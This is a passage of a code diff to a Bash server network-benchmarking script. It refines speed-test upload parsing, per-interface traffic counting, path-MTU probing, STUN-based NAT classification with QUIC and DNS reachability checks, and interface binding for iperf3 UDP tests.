-        "https://speed.cloudflare.com/__up" 2>/dev/null || echo 0)
+    if [[ -n "$RAW_PROXY" ]]; then
+        ul_raw=$(LC_ALL=C curl_s "$fam" "https://speed.cloudflare.com/__up" \
+            -H "Expect:" -o /dev/null -s --connect-timeout 4 --max-time 10 -X POST --data-binary "@$up_file" \
+            -w '%{http_code} %{speed_upload} %{size_upload}' 2>/dev/null || true)
+    else
+        ul_raw=$(LC_ALL=C curl_q ${USE_NIC:+--interface "$USE_NIC"} -"${fam}" -H "Expect:" -o /dev/null -s \
+            --connect-timeout 3 --max-time 8 -X POST --data-binary "@$up_file" \
+            -w '%{http_code} %{speed_upload} %{size_upload}' \
+            "https://speed.cloudflare.com/__up" 2>/dev/null || true)
+    fi
     rm -f "$up_file" 2>/dev/null || true
-    local dl_m ul_m
-    dl_m=$(awk -v b="${dl_bps:-0}" 'BEGIN { printf "%.1f", (b * 8.0) / 1000000.0 }')
-    ul_m=$(awk -v b="${ul_bps:-0}" 'BEGIN { printf "%.1f", (b * 8.0) / 1000000.0 }')
-    printf '%s|%s|%s|-|116000000\n' "$ul_m" "$dl_m" "$lat_ms"
+    IFS=' ' read -r ul_code ul_bps ul_sz <<<"$ul_raw"
+    if [[ "$ul_code" != "200" ]] || ! LC_ALL=C awk -v s="${ul_sz:-0}" 'BEGIN { exit !(s + 0 > 0) }'; then
+        ul_bps="0"; ul_sz="0"
+    fi
+
+    local dl_m ul_m tot_b
+    dl_m=$(LC_ALL=C awk -v b="${dl_bps:-0}" 'BEGIN { printf "%.1f", (b * 8.0) / 1000000.0 }')
+    ul_m=$(LC_ALL=C awk -v b="${ul_bps:-0}" 'BEGIN { printf "%.1f", (b * 8.0) / 1000000.0 }')
+    tot_b=$(LC_ALL=C awk -v d="${dl_sz:-0}" -v u="${ul_sz:-0}" 'BEGIN { printf "%.0f", (d + 0) + (u + 0) }')
+    printf '%s|%s|%s|-|%s\n' "$ul_m" "$dl_m" "$lat_ms" "${tot_b:-66000000}"
 }
 
-# Read total external NIC RX+TX bytes from /proc/net/dev
+# Read total external NIC RX+TX bytes from /proc/net/dev (scoped to target_nic when specified)
 read_netdev_rx_tx() {
+    local target_nic="${1:-}"
     [[ -r /proc/net/dev ]] || { echo "0 0"; return 0; }
-    awk -F'[: \t]+' '
+    LC_ALL=C awk -v TNIC="$target_nic" -F'[: \t]+' '
     NR > 2 {
         sub(/^[ \t]+/, "", $0)
         split($0, f, /[: \t]+/)
         nic = f[1]
-        if (nic == "lo" || nic ~ /^(docker|veth|br-|virbr)/) next
+        if (TNIC != "") {
+            if (nic != TNIC) next
+        } else {
+            if (nic == "lo" || nic ~ /^(docker|veth|br-|virbr)/) next
+        }
         rx += f[2] + 0
         tx += f[10] + 0
     }
@@ -14511,9 +19560,18 @@ probe_path_mtu_stack() {
         echo "|na"
         return 0
     fi
+    if [[ -n "$USE_NIC" ]]; then
+        local b_st="" b_ip=""
+        IFS='|' read -r b_st _ b_ip <<<"$(resolve_outbound_binding "$fam")"
+        if [[ "$b_st" == "mismatch" ]] || [[ "$b_st" == "ok" && -z "$b_ip" ]]; then
+            echo "|na"
+            return 0
+        fi
+    fi
+
     [[ "$if_mtu" =~ ^[0-9]+$ ]] || if_mtu=1500
     local cap_mtu=$if_mtu
-    ((cap_mtu > 1500 || cap_mtu < 1280)) && cap_mtu=1500
+    ((cap_mtu > 1500)) && cap_mtu=1500
 
     local hdr=28 t1="1.1.1.1" t2="8.8.8.8" min_mtu=576
     if [[ "$fam" == "6" ]]; then
@@ -14522,10 +19580,14 @@ probe_path_mtu_stack() {
         t2="2001:4860:4860::8888"
         min_mtu=1280
     fi
+    if ((cap_mtu < min_mtu)); then
+        echo "|na"
+        return 0
+    fi
 
-    local dst="" cand
+    local min_pay=$((min_mtu - hdr)) dst="" cand
     for cand in "$t1" "$t2"; do
-        local -a b_args=(-"$fam" -n -c 1 -W 1 -M "do" -s 56)
+        local -a b_args=(-"$fam" -n -c 1 -W 1 -M "do" -s "$min_pay")
         [[ -n "$USE_NIC" ]] && b_args+=(-I "$USE_NIC")
         if ping "${b_args[@]}" "$cand" >/dev/null 2>&1; then
             dst="$cand"
@@ -14540,12 +19602,12 @@ probe_path_mtu_stack() {
     local top_pay=$((cap_mtu - hdr))
     local -a t_args=(-"$fam" -n -c 1 -W 1 -M "do" -s "$top_pay")
     [[ -n "$USE_NIC" ]] && t_args+=(-I "$USE_NIC")
-    if ping "${t_args[@]}" "$dst" >/dev/null 2>&1; then
+    if ping "${t_args[@]}" "$dst" >/dev/null 2>&1 || ping "${t_args[@]}" "$dst" >/dev/null 2>&1; then
         printf '%d|ok\n' "$cap_mtu"
         return 0
     fi
 
-    local lo=$((min_mtu - hdr)) hi=$((top_pay - 1)) best=$((min_mtu - hdr)) mid
+    local lo=$min_pay hi=$((top_pay - 1)) best=$min_pay mid
     while ((lo <= hi)); do
         mid=$(((lo + hi) / 2))
         local -a m_args=(-"$fam" -n -c 1 -W 1 -M "do" -s "$mid")
@@ -14558,6 +19620,22 @@ probe_path_mtu_stack() {
         fi
     done
     printf '%d|clamped\n' "$((best + hdr))"
+}
+
+# Pure classifier combining STUN NAT codes and QUIC/DNS protocol reachability
+# Never reports overall UDP as "blocked" when QUIC/443 or DNS/53 succeeded (returns "stun_unreach" instead).
+# Args: <stun4_nat> <stun6_nat> <q4_ok> <d4_ok> <s4_ok> <q6_ok> <d6_ok> <s6_ok>
+resolve_udp_overall_nat_code() {
+    local nat4="$1" nat6="$2" q4="${3:-0}" d4="${4:-0}" s4="${5:-0}" q6="${6:-0}" d6="${7:-0}" s6="${8:-0}"
+    if [[ "$s4" == "1" && -n "$nat4" && "$nat4" != "na" && "$nat4" != "blocked" ]]; then
+        printf '%s\n' "$nat4"
+    elif [[ "$s6" == "1" && -n "$nat6" && "$nat6" != "na" && "$nat6" != "blocked" ]]; then
+        printf '%s\n' "$nat6"
+    elif [[ "$q4" == "1" || "$d4" == "1" || "$q6" == "1" || "$d6" == "1" ]]; then
+        printf 'stun_unreach\n'
+    else
+        printf 'blocked\n'
+    fi
 }
 
 # ==============================================================================
@@ -14577,25 +19655,38 @@ probe_udp_nat_and_protocols() {
         return 0
     fi
 
-    local bind4="" bind6=""
-    if [[ -n "$USE_NIC" ]] && command -v ip >/dev/null 2>&1; then
-        bind4=$(ip -4 -o addr show dev "$USE_NIC" 2>/dev/null | awk 'NR==1{sub(/\/.*/,"",$4);print $4}')
-        bind6=$(ip -6 -o addr show dev "$USE_NIC" scope global 2>/dev/null | awk 'NR==1{sub(/\/.*/,"",$4);print $4}')
+    local bind4="" bind6="" b4_dev="" b6_dev="" b4_st="none" b6_st="none"
+    if [[ -n "$USE_NIC" ]]; then
+        IFS='|' read -r b4_st b4_dev bind4 <<<"$(resolve_outbound_binding 4)"
+        IFS='|' read -r b6_st b6_dev bind6 <<<"$(resolve_outbound_binding 6)"
+        if [[ "$b4_st" == "mismatch" ]] || [[ "$b4_st" == "ok" && -z "$bind4" ]]; then
+            do_v4=0
+        fi
+        if [[ "$b6_st" == "mismatch" ]] || [[ "$b6_st" == "ok" && -z "$bind6" ]]; then
+            do_v6=0
+        fi
     fi
 
     if command -v python3 >/dev/null 2>&1; then
-        python3 -B - "$do_v4" "$do_v6" "$bind4" "$bind6" >"$out_file" 2>/dev/null <<'PYEOF' || true
+        python3 -B - "$do_v4" "$do_v6" "$bind4" "$bind6" "$b4_dev" "$b6_dev" >"$out_file" 2>/dev/null <<'PYEOF' || true
 import os, socket, struct, sys, time
 
 do_v4 = int(sys.argv[1]) if len(sys.argv) > 1 else 1
 do_v6 = int(sys.argv[2]) if len(sys.argv) > 2 else 0
 bind4 = sys.argv[3] if len(sys.argv) > 3 else ""
 bind6 = sys.argv[4] if len(sys.argv) > 4 else ""
+dev4 = sys.argv[5] if len(sys.argv) > 5 else ""
+dev6 = sys.argv[6] if len(sys.argv) > 6 else ""
 MAGIC = 0x2112A442
 
-def make_sock(fam, bind_ip, timeout=0.65):
+def make_sock(fam, bind_ip, bind_dev="", timeout=0.65):
     s = socket.socket(fam, socket.SOCK_DGRAM)
     s.settimeout(timeout)
+    if bind_dev:
+        try:
+            s.setsockopt(socket.SOL_SOCKET, 25, bind_dev.encode("utf-8") + b"\x00")
+        except Exception:
+            pass
     if bind_ip:
         s.bind((bind_ip, 0))
     return s
@@ -14702,11 +19793,11 @@ def get_local_ip_for(fam, dst_ip, bind_ip):
     except Exception:
         return ""
 
-def probe_quic(fam, targets, bind_ip):
+def probe_quic(fam, targets, bind_ip, bind_dev=""):
     for host in targets:
         s = None
         try:
-            s = make_sock(fam, bind_ip, 0.75)
+            s = make_sock(fam, bind_ip, bind_dev, 0.75)
             dcid = os.urandom(8)
             scid = os.urandom(8)
             pkt = b"\xc0\x1a\x2a\x3a\x4a\x08" + dcid + b"\x08" + scid
@@ -14730,11 +19821,11 @@ def probe_quic(fam, targets, bind_ip):
                 except Exception: pass
     return False, 0.0
 
-def probe_dns(fam, targets, bind_ip):
+def probe_dns(fam, targets, bind_ip, bind_dev=""):
     for host in targets:
         s = None
         try:
-            s = make_sock(fam, bind_ip, 0.75)
+            s = make_sock(fam, bind_ip, bind_dev, 0.75)
             txid = os.urandom(2)
             qtype = 28 if fam == socket.AF_INET6 else 1
             pkt = txid + b"\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x03one\x03one\x03one\x03one\x00" + struct.pack("!HH", qtype, 1)
@@ -14764,48 +19855,66 @@ def fmt_ms(ok, val):
     return f"{v:.2f}" if v < 0.995 else f"{v:.1f}"
 
 out = {}
-nat_code = "na"
-stun4_ok, stun4_ms = 0, 0.0
+nat4_code = "na"
+nat6_code = "na"
+q4_ok = d4_ok = q6_ok = d6_ok = False
+stun4_3478_ok, stun4_any_ok, stun4_ms = 0, 0, 0.0
+stun6_3478_ok, stun6_any_ok, stun6_ms = 0, 0, 0.0
 if do_v4:
-    stun_hosts = [
+    stun_hosts_3478 = [
         ("stun.sipgate.net", 3478),
-        ("stun.nextcloud.com", 443),
         ("stun.hot-chilli.net", 3478),
         ("stun.cloudflare.com", 3478),
     ]
-    s4 = make_sock(socket.AF_INET, bind4, 0.60)
+    stun_hosts_alt = [
+        ("stun.l.google.com", 19302),
+        ("stun.nextcloud.com", 443),
+    ]
+    s4 = make_sock(socket.AF_INET, bind4, dev4, 0.60)
     if not bind4:
         s4.bind(("0.0.0.0", 0))
     candidates = []
     seen_ips = set()
-    for h, p in stun_hosts:
-        try:
-            infos = socket.getaddrinfo(h, p, socket.AF_INET, socket.SOCK_DGRAM)
-        except Exception:
-            continue
-        for info in infos[:2]:
-            dst = info[4]
-            if dst[0] in seen_ips or not is_public_v4(dst[0]):
-                continue
-            seen_ips.add(dst[0])
-            res = stun_exchange(s4, dst, 0, tries=2, timeout=0.45)
-            if res and res["mapped"]:
-                candidates.append((dst, res))
-                if len(candidates) >= 2:
-                    break
-        if len(candidates) >= 2:
-            break
 
-    if not candidates:
-        nat_code = "blocked"
-    else:
-        chosen_dst, r1 = candidates[0]
-        stun4_ok = 1
+    def collect_stun_v4(host_list, max_cands=2):
+        global stun4_3478_ok
+        for h, p in host_list:
+            try:
+                infos = socket.getaddrinfo(h, p, socket.AF_INET, socket.SOCK_DGRAM)
+            except Exception:
+                continue
+            for info in infos[:2]:
+                dst = info[4]
+                if dst[0] in seen_ips or not is_public_v4(dst[0]):
+                    continue
+                seen_ips.add(dst[0])
+                res = stun_exchange(s4, dst, 0, tries=2, timeout=0.45)
+                if res and res["mapped"]:
+                    if p == 3478:
+                        stun4_3478_ok = 1
+                    candidates.append((dst, res))
+                    if len(candidates) >= max_cands:
+                        return
+
+    collect_stun_v4(stun_hosts_3478, 2)
+    if len(candidates) < 2:
+        collect_stun_v4(stun_hosts_alt, 2)
+
+    if candidates:
+        stun4_any_ok = 1
+        chosen_idx = 0
+        for idx_c, (c_dst, c_res) in enumerate(candidates):
+            c_alt = c_res.get("other")
+            if c_alt and is_public_v4(c_alt[0]) and c_alt[0] != c_dst[0] and c_alt[1] != c_dst[1]:
+                chosen_idx = idx_c
+                break
+        chosen_dst, r1 = candidates[chosen_idx]
         stun4_ms = r1["rtt"]
         map1 = r1["mapped"]
         alt = r1["other"]
         if alt and not is_public_v4(alt[0]):
             alt = None
+        has_rfc5780_alt = bool(alt and alt[0] != chosen_dst[0] and alt[1] != chosen_dst[1])
         lip = get_local_ip_for(socket.AF_INET, chosen_dst[0], bind4)
         is_pub = (lip == map1[0])
 
@@ -14813,53 +19922,70 @@ if do_v4:
         r2 = stun_exchange(s4, chosen_dst, 0x06, tries=2, timeout=0.45)
         cr_diff_ip = bool(r2 and r2.get("src") and r2["src"][0] != chosen_dst[0] and r2["src"][1] != chosen_dst[1])
         if cr_diff_ip:
-            nat_code = "open" if is_pub else "nat1"
+            nat4_code = "open" if is_pub else "nat1"
         elif is_pub:
-            nat_code = "fw"
+            # Only classify stateful firewall when server explicitly advertised OTHER-ADDRESS/CHANGED-ADDRESS
+            # and the alternate-IP reply timed out (if server ignored CR and replied from chosen_dst, filtering is unknown).
+            if has_rfc5780_alt and r2 is None:
+                nat4_code = "fw"
+            else:
+                nat4_code = "stun_ok"
         else:
             # Test I-alt: Compare external mapped IP:Port from SAME socket to a second distinct public IP
             alt_dst = None
             if alt and alt[0] != chosen_dst[0]:
                 alt_dst = alt
-            elif len(candidates) >= 2:
-                alt_dst = candidates[1][0]
-            r1_alt = stun_exchange(s4, alt_dst, 0, tries=2, timeout=0.45) if alt_dst else None
-            if r1_alt and r1_alt["mapped"] and r1_alt["mapped"] != map1:
-                nat_code = "nat4"
             else:
-                r3 = stun_exchange(s4, chosen_dst, 0x02, tries=2, timeout=0.45)
-                cr_diff_port = bool(r3 and r3.get("src") and r3["src"][1] != chosen_dst[1])
-                nat_code = "nat2" if cr_diff_port else "nat3"
+                for c_dst, _ in candidates:
+                    if c_dst[0] != chosen_dst[0]:
+                        alt_dst = c_dst
+                        break
+            r1_alt = stun_exchange(s4, alt_dst, 0, tries=2, timeout=0.45) if alt_dst else None
+            if r1_alt and r1_alt["mapped"]:
+                if r1_alt["mapped"] != map1:
+                    nat4_code = "nat4"
+                else:
+                    r3 = stun_exchange(s4, chosen_dst, 0x02, tries=2, timeout=0.45)
+                    cr_diff_port = bool(r3 and r3.get("src") and r3["src"][1] != chosen_dst[1])
+                    if cr_diff_port:
+                        nat4_code = "nat2"
+                    elif has_rfc5780_alt and r2 is None and r3 is None:
+                        nat4_code = "nat3"
+                    else:
+                        nat4_code = "stun_ok"
+            else:
+                nat4_code = "stun_ok"
     try:
         s4.close()
     except Exception:
         pass
 
-    q4_ok, q4_ms = probe_quic(socket.AF_INET, ["1.1.1.1", "8.8.8.8"], bind4)
-    d4_ok, d4_ms = probe_dns(socket.AF_INET, ["1.1.1.1", "8.8.8.8"], bind4)
+    q4_ok, q4_ms = probe_quic(socket.AF_INET, ["1.1.1.1", "8.8.8.8"], bind4, dev4)
+    d4_ok, d4_ms = probe_dns(socket.AF_INET, ["1.1.1.1", "8.8.8.8"], bind4, dev4)
     out["quic_v4_ok"] = 1 if q4_ok else 0
     out["quic_v4_ms"] = fmt_ms(q4_ok, q4_ms)
     out["dns_v4_ok"] = 1 if d4_ok else 0
     out["dns_v4_ms"] = fmt_ms(d4_ok, d4_ms)
-    out["stun_v4_ok"] = stun4_ok
-    out["stun_v4_ms"] = fmt_ms(bool(stun4_ok), stun4_ms)
+    out["stun_v4_ok"] = stun4_3478_ok
+    out["stun_any_v4_ok"] = stun4_any_ok
+    out["stun_v4_ms"] = fmt_ms(bool(stun4_any_ok), stun4_ms)
 
 if do_v6:
-    stun6_ok, stun6_ms = 0, 0.0
-    for h, p in [("stun.cloudflare.com", 3478), ("stun.sipgate.net", 3478)]:
+    for h, p in [("stun.cloudflare.com", 3478), ("stun.sipgate.net", 3478), ("stun.l.google.com", 19302)]:
         s6 = None
         try:
             infos = socket.getaddrinfo(h, p, socket.AF_INET6, socket.SOCK_DGRAM)
             if not infos:
                 continue
-            s6 = make_sock(socket.AF_INET6, bind6, 0.60)
+            s6 = make_sock(socket.AF_INET6, bind6, dev6, 0.60)
             r6 = stun_exchange(s6, infos[0][4][:2], 0, tries=2, timeout=0.50)
             if r6 and r6["mapped"]:
-                stun6_ok = 1
+                if p == 3478:
+                    stun6_3478_ok = 1
+                stun6_any_ok = 1
                 stun6_ms = r6["rtt"]
-                if nat_code == "na":
-                    lip6 = get_local_ip_for(socket.AF_INET6, infos[0][4][0], bind6)
-                    nat_code = "open6" if lip6 == r6["mapped"][0] else "nat_detected"
+                lip6 = get_local_ip_for(socket.AF_INET6, infos[0][4][0], bind6)
+                nat6_code = "open6" if lip6 == r6["mapped"][0] else "nat_detected"
                 break
         except Exception:
             pass
@@ -14867,16 +19993,26 @@ if do_v6:
             if s6:
                 try: s6.close()
                 except Exception: pass
-    if nat_code == "na":
-        nat_code = "blocked"
-    q6_ok, q6_ms = probe_quic(socket.AF_INET6, ["2606:4700:4700::1111", "2001:4860:4860::8888"], bind6)
-    d6_ok, d6_ms = probe_dns(socket.AF_INET6, ["2606:4700:4700::1111", "2001:4860:4860::8888"], bind6)
+    q6_ok, q6_ms = probe_quic(socket.AF_INET6, ["2606:4700:4700::1111", "2001:4860:4860::8888"], bind6, dev6)
+    d6_ok, d6_ms = probe_dns(socket.AF_INET6, ["2606:4700:4700::1111", "2001:4860:4860::8888"], bind6, dev6)
     out["quic_v6_ok"] = 1 if q6_ok else 0
     out["quic_v6_ms"] = fmt_ms(q6_ok, q6_ms)
     out["dns_v6_ok"] = 1 if d6_ok else 0
     out["dns_v6_ms"] = fmt_ms(d6_ok, d6_ms)
-    out["stun_v6_ok"] = stun6_ok
-    out["stun_v6_ms"] = fmt_ms(bool(stun6_ok), stun6_ms)
+    out["stun_v6_ok"] = stun6_3478_ok
+    out["stun_any_v6_ok"] = stun6_any_ok
+    out["stun_v6_ms"] = fmt_ms(bool(stun6_any_ok), stun6_ms)
+
+if not do_v4 and not do_v6:
+    nat_code = "untested"
+elif stun4_any_ok and nat4_code not in ("na", "blocked"):
+    nat_code = nat4_code
+elif stun6_any_ok and nat6_code not in ("na", "blocked"):
+    nat_code = nat6_code
+elif q4_ok or d4_ok or q6_ok or d6_ok:
+    nat_code = "stun_unreach"
+else:
+    nat_code = "blocked"
 
 out["nat_code"] = nat_code
 for k, v in out.items():
@@ -14885,9 +20021,9 @@ PYEOF
         [[ -s "$out_file" ]] && return 0
     fi
 
-    # Tier 2 pure-Bash /dev/udp fallback (when python3 is absent on minimal containers)
-    local d4=0 q4=0 s4=0
-    if ((do_v4 == 1)); then
+    # Tier 2 pure-Bash /dev/udp fallback (when python3 is absent on minimal containers, unbound direct IPv4 only)
+    if ((do_v4 == 1)) && [[ -z "$USE_NIC" ]]; then
+        local d4=0 q4=0 s4=0
         if timeout 2 bash -c 'exec 3<>/dev/udp/1.1.1.1/53 && printf "\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x03one\x03one\x03one\x03one\x00\x00\x01\x00\x01" >&3 && head -c 4 <&3 | wc -c' 2>/dev/null | grep -q '4'; then
             d4=1
         fi
@@ -14897,13 +20033,19 @@ PYEOF
         if timeout 2 bash -c 'exec 3<>/dev/udp/stun.cloudflare.com/3478 && printf "\x00\x01\x00\x00\x21\x12\xa4\x42123456789012" >&3 && head -c 8 <&3 | wc -c' 2>/dev/null | grep -q '8'; then
             s4=1
         fi
+        local fb_nat
+        fb_nat=$(resolve_udp_overall_nat_code "$( ((s4 == 1)) && echo "stun_ok" || echo "" )" "" "$q4" "$d4" "$s4" 0 0 0)
+        {
+            printf 'nat_code=%s\n' "$fb_nat"
+            printf 'quic_v4_ok=%d\n' "$q4"
+            printf 'dns_v4_ok=%d\n' "$d4"
+            printf 'stun_v4_ok=%d\n' "$s4"
+        } >"$out_file"
+        return 0
     fi
-    {
-        printf 'nat_code=%s\n' "$( ((s4 == 1)) && echo "stun_ok" || echo "blocked" )"
-        printf 'quic_v4_ok=%d\n' "$q4"
-        printf 'dns_v4_ok=%d\n' "$d4"
-        printf 'stun_v4_ok=%d\n' "$s4"
-    } >"$out_file"
+
+    # Neither Python UDP sockets nor unbound IPv4 /dev/udp could execute (e.g. IPv6-only or -i bound without python3)
+    printf 'nat_code=untested\n' >"$out_file"
 }
 
 # ==============================================================================
@@ -14913,6 +20055,9 @@ PYEOF
 # ==============================================================================
 run_iperf3_udp_single_endpoint() {
     local iperf_bin="$1" host="$2" port_lo="$3" port_hi="$4" rate="${5:-200M}" dur="${6:-3}" fam="${7:-4}"
+    local -a _IPERF_BIND_ARGS=()
+    _prepare_iperf3_bind_args "$iperf_bin" "$fam" || return 1
+
     # Fast-skip IPv4-only literals or non-AAAA hostnames when testing IPv6 (-6)
     if [[ "$fam" == "6" ]]; then
         [[ "$host" =~ ^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+$ ]] && return 1
@@ -14928,11 +20073,6 @@ run_iperf3_udp_single_endpoint() {
     ((span < max_tries)) && max_tries="$span"
     local base_off=$((RANDOM % span))
 
-    local bind_ip=""
-    if [[ -n "$USE_NIC" ]]; then
-        bind_ip=$(ip -"${fam}" -o addr show dev "$USE_NIC" 2>/dev/null | awk 'NR==1{sub(/\/.*/,"",$4);print $4}')
-    fi
-
     local tx_mbps="0" tx_jit="0" tx_loss="0" tx_pkts="0" ok_tx=0
     local rx_mbps="0" rx_jit="0" rx_loss="0" rx_pkts="0" ok_rx=0
     local attempt port j_out
@@ -14941,8 +20081,7 @@ run_iperf3_udp_single_endpoint() {
     local u_rc=0
     for ((attempt = 0; attempt < max_tries; attempt++)); do
         port=$((port_lo + (base_off + attempt) % span))
-        local -a u_args=(-"$fam" -c "$host" -p "$port" -u -b "$rate" -l 1200 -t "$dur" --connect-timeout 2200 -J)
-        [[ -n "$bind_ip" ]] && u_args+=(-B "$bind_ip")
+        local -a u_args=(-"$fam" -c "$host" -p "$port" -u -b "$rate" -l 1200 -t "$dur" --connect-timeout 2200 -J "${_IPERF_BIND_ARGS[@]}")
         u_rc=0
         j_out=$(timeout $((dur + 4)) "$iperf_bin" "${u_args[@]}" 2>/dev/null) || u_rc=$?
         if [[ -n "$j_out" && "$j_out" != *"\"error\""* && "$j_out" == *"\"end\""* ]]; then
@@ -14954,7 +20093,7 @@ run_iperf3_udp_single_endpoint() {
                     (.end.sum_received.packets // .end.sum.packets // 0)
                 ] | @tsv' <<<"$j_out" 2>/dev/null
             )
-            if awk -v p="${tx_pkts:-0}" -v m="${tx_mbps:-0}" 'BEGIN { exit !(p + 0 >= 20 && m + 0 > 0.1) }'; then
+            if LC_ALL=C awk -v p="${tx_pkts:-0}" -v m="${tx_mbps:-0}" 'BEGIN { exit !(p + 0 >= 20 && m + 0 > 0.1) }'; then
                 ok_tx=1
                 break
             fi
@@ -14973,8 +20112,7 @@ run_iperf3_udp_single_endpoint() {
     base_off=$(((base_off + 3) % span))
     for ((attempt = 0; attempt < max_tries; attempt++)); do
         port=$((port_lo + (base_off + attempt) % span))
-        local -a u_args=(-"$fam" -c "$host" -p "$port" -u -b "$rate" -l 1200 -t "$dur" -R --connect-timeout 2200 -J)
-        [[ -n "$bind_ip" ]] && u_args+=(-B "$bind_ip")
+        local -a u_args=(-"$fam" -c "$host" -p "$port" -u -b "$rate" -l 1200 -t "$dur" -R --connect-timeout 2200 -J "${_IPERF_BIND_ARGS[@]}")
         u_rc=0
         j_out=$(timeout $((dur + 4)) "$iperf_bin" "${u_args[@]}" 2>/dev/null) || u_rc=$?
         if [[ -n "$j_out" && "$j_out" != *"\"error\""* && "$j_out" == *"\"end\""* ]]; then
@@ -14986,7 +20124,7 @@ run_iperf3_udp_single_endpoint() {
                     (.end.sum_received.packets // .end.sum.packets // 0)
                 ] | @tsv' <<<"$j_out" 2>/dev/null
             )
-            if awk -v p="${rx_pkts:-0}" -v m="${rx_mbps:-0}" 'BEGIN { exit !(p + 0 >= 20 && m + 0 > 0.1) }'; then
+            if LC_ALL=C awk -v p="${rx_pkts:-0}" -v m="${rx_mbps:-0}" 'BEGIN { exit !(p + 0 >= 20 && m + 0 > 0.1) }'; then
                 ok_rx=1
                 break
             fi
@@ -14999,7 +20137,7 @@ run_iperf3_udp_single_endpoint() {
 
     [[ $ok_tx -eq 0 && $ok_rx -eq 0 ]] && return 1
     local avg_jit
-    avg_jit=$(awk -v jt="$tx_jit" -v jr="$rx_jit" -v ot="$ok_tx" -v orx="$ok_rx" 'BEGIN {
+    avg_jit=$(LC_ALL=C awk -v jt="$tx_jit" -v jr="$rx_jit" -v ot="$ok_tx" -v orx="$ok_rx" 'BEGIN {
         n = ot + orx
         if (n <= 0) { printf "0.00"; exit }
         s = (ot ? jt + 0 : 0) + (orx ? jr + 0 : 0)
@@ -15099,12 +20237,22 @@ run_module_network() {
     local lat_samples=10
 
     # ---------------- Local Stack Metadata ----------------
-    local def_nic="" nic_mtu="" tcp_cc="" qdisc="" tcp_fo="" rmem_max="" wmem_max=""
+    local def_nic="" bound_nic="" nic_mtu="" tcp_cc="" qdisc="" tcp_fo="" rmem_max="" wmem_max=""
     if command -v ip >/dev/null 2>&1; then
         def_nic=$(ip route show default 2>/dev/null | awk '{for(i=1;i<=NF;i++) if($i=="dev"){print $(i+1); exit}}')
         [[ -z "$def_nic" ]] && def_nic=$(ip -6 route show default 2>/dev/null | awk '{for(i=1;i<=NF;i++) if($i=="dev"){print $(i+1); exit}}')
     fi
-    [[ -n "$USE_NIC" && -d "/sys/class/net/$USE_NIC" ]] && def_nic="$USE_NIC"
+    if [[ -n "$USE_NIC" ]]; then
+        if [[ -d "/sys/class/net/$USE_NIC" ]]; then
+            bound_nic="$USE_NIC"
+        else
+            local _bs _bd
+            IFS='|' read -r _bs _bd _ <<<"$(resolve_outbound_binding 4)"
+            [[ "$_bs" != "ok" || -z "$_bd" ]] && IFS='|' read -r _bs _bd _ <<<"$(resolve_outbound_binding 6)"
+            [[ -n "$_bd" && -d "/sys/class/net/$_bd" ]] && bound_nic="$_bd"
+        fi
+        [[ -n "$bound_nic" ]] && def_nic="$bound_nic"
+    fi
     [[ -n "$def_nic" && -r "/sys/class/net/$def_nic/mtu" ]] && nic_mtu=$(cat "/sys/class/net/$def_nic/mtu" 2>/dev/null || true)
     [[ -r /proc/sys/net/ipv4/tcp_congestion_control ]] && tcp_cc=$(cat /proc/sys/net/ipv4/tcp_congestion_control 2>/dev/null || true)
     [[ -r /proc/sys/net/core/default_qdisc ]] && qdisc=$(cat /proc/sys/net/core/default_qdisc 2>/dev/null || true)
@@ -15160,7 +20308,7 @@ run_module_network() {
 
     # ---------------- Stage 2: NextTrace 9-Route China Return Analysis ----------------
     local nt_bin=""
-    if [[ $SKIP_TRACE -eq 0 && ( $HAS_V4 -eq 1 || $HAS_V6 -eq 1 ) ]]; then
+    if [[ $SKIP_TRACE -eq 0 && -z "$RAW_PROXY" && ( $HAS_V4 -eq 1 || $HAS_V6 -eq 1 ) ]]; then
         start_spinner "$tag_lbl" "${L[prog_net_tr]}" 40
         nt_bin=$(resolve_nexttrace_bin 2>/dev/null || true)
 
@@ -15186,10 +20334,13 @@ run_module_network() {
         done
         wait
 
-        local sh_ct_b="" sh_cu_b="" sh_cm_b=""
-        [[ -f "$dir/tr_sh_ct.sum" ]] && IFS='|' read -r _ sh_ct_b _ _ <"$dir/tr_sh_ct.sum"
-        [[ -f "$dir/tr_sh_cu.sum" ]] && IFS='|' read -r _ sh_cu_b _ _ <"$dir/tr_sh_cu.sum"
-        [[ -f "$dir/tr_sh_cm.sum" ]] && IFS='|' read -r _ sh_cm_b _ _ <"$dir/tr_sh_cm.sum"
+        local sh_ct_t="" sh_cu_t="" sh_cm_t="" sh_ct_b="" sh_cu_b="" sh_cm_b=""
+        [[ -f "$dir/tr_sh_ct.sum" ]] && IFS='|' read -r sh_ct_t sh_ct_b _ _ <"$dir/tr_sh_ct.sum"
+        [[ -f "$dir/tr_sh_cu.sum" ]] && IFS='|' read -r sh_cu_t sh_cu_b _ _ <"$dir/tr_sh_cu.sum"
+        [[ -f "$dir/tr_sh_cm.sum" ]] && IFS='|' read -r sh_cm_t sh_cm_b _ _ <"$dir/tr_sh_cm.sum"
+        [[ "$sh_ct_t" == "fail" ]] && sh_ct_b=""
+        [[ "$sh_cu_t" == "fail" ]] && sh_cu_b=""
+        [[ "$sh_cm_t" == "fail" ]] && sh_cm_b=""
         if [[ -n "$sh_ct_b" || -n "$sh_cu_b" || -n "$sh_cm_b" ]]; then
             SUMMARY_PILLS_PLAIN+="${SUMMARY_PILLS_PLAIN:+ · }${sh_ct_b:-CT}/${sh_cu_b:-CU}/${sh_cm_b:-CM}"
         fi
@@ -15197,7 +20348,7 @@ run_module_network() {
 
     # ---------------- Stage 3: Global Throughput Benchmark (Dual-Stack Nearest 8T + Shuffled Global 1T) ----------------
     local rx0=0 tx0=0 rx1=0 tx1=0
-    read -r rx0 tx0 < <(read_netdev_rx_tx)
+    read -r rx0 tx0 < <(read_netdev_rx_tx "$bound_nic")
 
     local do_sp4=0 do_sp6=0
     [[ $HAS_V4 -eq 1 && $CHECK_V4 -eq 1 ]] && do_sp4=1
@@ -15210,8 +20361,10 @@ run_module_network() {
 
     if [[ $SKIP_SPEED -eq 0 && ( $do_sp4 -eq 1 || $do_sp6 -eq 1 ) ]]; then
         local iperf_bin="" st_bin=""
-        iperf_bin=$(resolve_iperf3_bin 2>/dev/null || true)
-        st_bin=$(resolve_speedtest_go_bin 2>/dev/null || true)
+        if [[ -z "$RAW_PROXY" ]]; then
+            iperf_bin=$(resolve_iperf3_bin 2>/dev/null || true)
+            st_bin=$(resolve_speedtest_go_bin 2>/dev/null || true)
+        fi
 
